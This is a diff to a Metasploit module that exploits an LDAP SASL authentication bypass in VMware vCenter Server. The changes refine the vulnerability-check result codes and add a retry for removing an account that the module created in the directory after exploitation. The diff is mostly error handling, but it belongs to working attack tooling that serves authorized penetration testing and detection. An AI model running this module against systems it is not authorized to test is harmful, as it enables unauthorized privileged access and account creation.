@@ -15,12 +15,13 @@ class MetasploitModule < Msf::Auxiliary
   prepend Msf::Exploit::Remote::AutoCheck
 
   class DirectoryError < Rex::RuntimeError; end
+  class CleanupConnectionError < DirectoryError; end
 
   def initialize(info = {})
     super(
       update_info(
         info,
-        'Name' => 'VMware vCenter Server LDAP SASL Authentication Bypass',
+        'Name' => 'VMware vCenter Server LDAP SASL Authentication Bypass (CVE-2026-123903)',
         'Description' => %q{
           This module exploits a failed LDAP SASL SRP bind that leaves the claimed
           identity's access information on a vmdir connection. A read-only proof
@@ -133,7 +134,7 @@ class MetasploitModule < Msf::Auxiliary
       )
       result[:bind_code] = ldap.get_operation_result.code
       unless challenge_seen && result[:bind_code] == Net::LDAP::ResultCodeInvalidCredentials
-        result[:check] = Exploit::CheckCode::Detected("LDAP SRP did not reach the expected invalid-proof result (code #{result[:bind_code]}); verify CLAIM_UPN")
+        result[:check] = Exploit::CheckCode::Unknown("LDAP SRP did not reach the expected invalid-proof result (code #{result[:bind_code]}); verify CLAIM_UPN")
         return yield(ldap, result)
       end
 
@@ -141,7 +142,7 @@ class MetasploitModule < Msf::Auxiliary
       if elevated_read?(result[:baseline], result[:after])
         result[:check] = Exploit::CheckCode::Vulnerable("A rejected SASL bind as #{result[:claim]} exposed protected vmdir data on the same connection")
       else
-        result[:check] = Exploit::CheckCode::Detected('SRP rejected the proof without a demonstrable increase in directory access; the target may be patched or CLAIM_UPN may lack privileges')
+        result[:check] = Exploit::CheckCode::Safe("SRP rejected the proof as #{result[:claim]} without increasing directory access; the target may be patched or CLAIM_UPN may lack privileges")
       end
       yield ldap, result
     end
@@ -322,9 +323,18 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def cleanup_created_account(ldap, context, account, membership_attempted, reconnect: false)
-    return remove_created_account(ldap, context[:group_dn], account, membership_attempted) unless reconnect
+    unless reconnect
+      begin
+        return remove_created_account(ldap, context[:group_dn], account, membership_attempted)
+      rescue Rex::ConnectionError, Rex::TimeoutError, Timeout::Error, IOError, SystemCallError, OpenSSL::SSL::SSLError, Net::LDAP::Error, CleanupConnectionError => e
+        elog("Cleanup of #{account[:dn]} was interrupted", error: e)
+        vprint_warning("Cleanup of #{account[:dn]} was interrupted: #{e.message}; retrying on a fresh connection")
+      end
+    end
 
-    vprint_status("Reconnecting to reconcile the interrupted provisioning of #{account[:dn]}")
+    # Retry interrupted teardown once. Ordinary LDAP failures and ownership
+    # mismatches return false above and must not be overridden by reconnecting.
+    vprint_status("Reconnecting to reconcile the interrupted provisioning or cleanup of #{account[:dn]}")
     with_bypass do |recovery, result|
       unless result[:check] == Exploit::CheckCode::Vulnerable && result[:base_dn].casecmp?(context[:base_dn])
         raise DirectoryError, 'A privileged connection to the original naming context could not be recovered'
@@ -382,7 +392,6 @@ class MetasploitModule < Msf::Auxiliary
     end
   rescue Rex::ConnectionError, Rex::TimeoutError, Timeout::Error, IOError, SystemCallError, OpenSSL::SSL::SSLError, Net::LDAP::Error => e
     elog("#{description} failed", error: e)
-    print_warning("#{description} failed: #{e.message}; manual cleanup is required")
-    false
+    raise CleanupConnectionError, "#{description} failed: #{e.message}"
   end
 end
